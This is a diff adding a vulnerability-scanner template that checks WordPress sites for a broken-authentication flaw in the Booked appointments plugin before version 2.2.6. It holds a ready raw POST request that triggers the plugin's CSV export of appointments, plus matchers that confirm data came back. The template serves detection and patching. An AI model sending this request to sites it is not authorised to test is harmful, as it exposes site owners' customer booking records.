@@ -1,0 +1,48 @@
+id: booked-export-csv
+name: Booked < 2.2.6 - Broken Authentication
+author: random-robbie
+severity: high
+description: The Booked plugin for WordPress is vulnerable to authorization bypass due to missing capability checks on several functions hooked via AJAX actions in versions up to, and including, 2.2.5. This makes it possible for authenticated attackers with subscriber-level permissions and above to execute several unauthorized actions.
+tags:
+- wordpress
+- wpscan
+- wp-plugin
+- wp
+- booked
+- bypass
+- vuln
+- nuclei
+references:
+- https://codecanyon.net/item/booked-appointments-appointment-booking-for-wordpress/9466968
+- http://boxyupdates.com/changelog.php?p=booked
+- https://wpscan.com/vulnerability/10107
+info:
+  remediation: Fixed in version 2.2.6
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /wp-admin/admin-post.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+
+    booked_export_appointments_csv='
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - End Time
+    - Start Time
+    - Calendar
+  - type: word
+    part: header
+    words:
+    - text/csv
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
